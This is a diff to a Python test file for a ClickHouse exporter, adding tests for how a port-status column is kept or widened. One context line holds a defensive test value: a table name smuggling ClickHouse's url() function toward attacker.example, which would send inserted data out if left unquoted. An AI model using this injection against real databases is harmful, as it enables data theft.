@@ -304,6 +304,31 @@ def test_clickhouse_insert_gets_the_quoted_table_name(backend):
     assert backend.writes[0]["table"] == "`FUNCTION url(\\'http://attacker.example/x\\', Native)`"
 
 
+def test_clickhouse_never_narrows_a_column(backend, monkeypatch):
+    """The status of a port is its response time, `False` when it does not answer,
+    None before the first scan: the stored response times must survive."""
+    exporter = run("clickhouse")
+    backend.sql.clear()
+    backend.writes.clear()
+    described = [("time", "DateTime"), ("status", "Nullable(Float64)")]
+    monkeypatch.setattr(exporter.client, "query", lambda sql: types.SimpleNamespace(result_rows=described))
+    for status in (False, None, 200, 0.02):
+        exporter.export("ports", ["time", "status"], [[datetime.now(), status]])
+    assert not [sql for sql in backend.sql if sql.startswith("ALTER")]
+    assert [doc["rows"][0][1] for doc in backend.writes] == [0.0, None, 200.0, 0.02]
+
+
+def test_clickhouse_widens_a_column_and_converts_its_values(backend, monkeypatch):
+    exporter = run("clickhouse")
+    backend.sql.clear()
+    backend.writes.clear()
+    described = [("time", "DateTime"), ("status", "Nullable(Float64)")]
+    monkeypatch.setattr(exporter.client, "query", lambda sql: types.SimpleNamespace(result_rows=described))
+    exporter.export("ports", ["time", "status"], [[datetime.now(), 0.02], [datetime.now(), "Error"]])
+    assert "ALTER TABLE `ports` MODIFY COLUMN `status` Nullable(String)" in backend.sql
+    assert [row[1] for row in backend.writes[0]["rows"]] == ["0.02", "Error"]
+
+
 def test_clickhouse_update_leaves_the_plugin_view_and_the_store_untouched(backend):
     """Port of v4 #3767."""
     config = make_config({"clickhouse": SECTIONS["clickhouse"], "fakecollection": {"rx_careful": "60"}})
